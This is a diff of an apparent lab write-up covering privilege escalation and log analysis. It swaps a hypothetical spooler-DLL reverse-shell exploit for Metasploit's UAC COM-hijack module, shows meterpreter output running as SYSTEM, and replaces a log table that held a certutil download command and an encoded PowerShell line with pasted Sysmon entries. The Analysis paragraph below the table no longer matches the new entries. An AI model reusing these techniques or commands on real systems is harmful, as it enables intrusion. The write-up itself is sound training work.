@@ -98,9 +98,12 @@ $ ls -l data.7z
 
 
 ### Phase 4: Privilege Escalation
-**Vulnerability:** CVE-2023-XXXXX (Hypothetical Print Spooler Flaw)
-**Root Cause:** The service allows standard users to write to a shared memory object that is later read by the SYSTEM process without sanitization.
-**Exploit Mechanism:** Crafted a malicious DLL that, when loaded into the spooler context, executes a reverse shell as SYSTEM.
+
+After attempting multiple vulnerabilities such as COMahawk and LUAFV MAXIMUM_ACCESS, I landed on the msfconsole module bypassuac_comhijack.
+
+**Vulnerability:** Windows UAC Protection Bypass via COM Handler Hijacking
+**Root Cause:** The root cause originates from a trust in per-user COM Registration mixed with auto-elevated processes.
+**Exploit Mechanism:** The technique hijacks the standard UAC line of events to inject a DLL, altering the outcome.
 
 **Verification:**
 ```bash
@@ -111,9 +114,9 @@ Server username: NT AUTHORITY\SYSTEM
 **C2 Verification (vssadmin):**
 ```bash
 meterpreter > shell
-Microsoft Windows [Version 10.0.19045.3803]
+Microsoft Windows [Version 10.0.1763.3046]
 C:\Windows\system32>vssadmin list shadows
-shadowset {a1b2c3d4-...} created at: 2023-10-12T14:30:00.1234567Z
+No items found that satisfy the query.
 ```
 
 ### Phase 5: Log Analysis
@@ -121,11 +124,39 @@ shadowset {a1b2c3d4-...} created at: 2023-10-12T14:30:00.1234567Z
 
 **NOTE: Copy and paste your Sysmon logs into Claude and have it format it like the table below.**
 
-| Timestamp | Process | Parent | Command Line |
-| :--- | :--- | :--- | :--- |
-| 14:20:01 | `WINWORD.EXE` | `explorer.exe` | `C:\Users\jdoe\Desktop\Invoice.pdf` | 
-| 14:20:05 | `cmd.exe` | `WINWORD.EXE` | `cmd /c certutil -urlcache -split -f http://...` | 
-| 14:25:10 | `powershell.exe` | `explorer.exe` | `powershell -enc JABzAD0A...` |
+<html>
+<body>
+<!--StartFragment-->
+Timestamp | Process | Parent | Command Line
+-- | -- | -- | --
+22:19:44 | VmeirAs.exe (PID 664) | — | [Event 5 – Process terminated] C:\Users\CHAMPU~1\AppData\Local\Temp\VmeirAs.exe
+22:27:49 | SDXHelper.exe (PID 1472) | — | —
+22:27:49 | SDXHelper.exe (PID 5568) | — | —
+22:27:50 | <unknown process> (PID 1472) | — | [Event 22 – DNS] ecs.office.com → ecs.office.trafficmanager.net
+22:36:48 | whoami.exe (SysWOW64, PID 5424) | — | —
+22:37:01 | whoami.exe (SysWOW64, PID 4688) | — | —
+22:46:12 | services.exe (PID 628) | — | [Event 13 – Registry, T1031/T1050] HKLM\...\Services\esyywz\Start = DWORD 0x3
+22:46:12 | services.exe (PID 628) | — | [Event 13 – Registry, T1031/T1050] HKLM\...\Services\esyywz\ImagePath = cmd.exe /c echo esyywz > \\.\pipe\esyywz
+22:46:15 | leviathan.exe (PID 1608) | — | [Event 3 – Network] C:\Users\champuser\Downloads\leviathan.exe
+22:48:50 | leviathan.exe (PID 1608) | — | [Event 3 – Network] tcp, Initiated: true
+22:51:14 | svchost.exe (PID 3892) | — | —
+22:51:14 | cmd.exe (PID 1208) | — | —
+22:51:26 | VSSVC.exe (PID 200) | — | —
+22:53:23 | taskhostw.exe (PID 5748) | — | —
+22:53:23 | TrustedInstaller.exe (PID 712) | — | —
+22:53:23 | TiWorker.exe (WinSxS servicing stack, PID 6076) | — | —
+22:57:31 | taskhostw.exe (PID 4940) | — | —
+22:58:02 | SppExtComObj.exe (PID 5684) | — | [Event 22 – DNS] _ldap._tcp.dc._msdcs.WORKGROUP (status 9003)
+22:58:03 | SppExtComObj.exe (PID 5684) | — | [Event 22 – DNS] _VLMCS._TCP (status 9003)
+23:01:49 | taskhostw.exe (PID 3468) | — | —
+23:09:51 | leviathan.exe (PID 1608) | — | [Event 3 – Network] C:\Users\champuser\Downloads\leviathan.exe
+23:10:23 | taskhostw.exe (PID 2504) | — | —
+23:10:23 | TrustedInstaller.exe (PID 4136) | — | —
+23:10:23 | TiWorker.exe (WinSxS servicing stack, PID 3652) | — | —
+
+<!--EndFragment-->
+</body>
+</html>
 **Analysis:**
 The initial macro execution spawned `cmd.exe` from `WINWORD.EXE`, which is a strong indicator of compromise. However, the subsequent PowerShell execution was obfuscated and did not trigger standard AMSI logging due to a misconfigured policy.
 
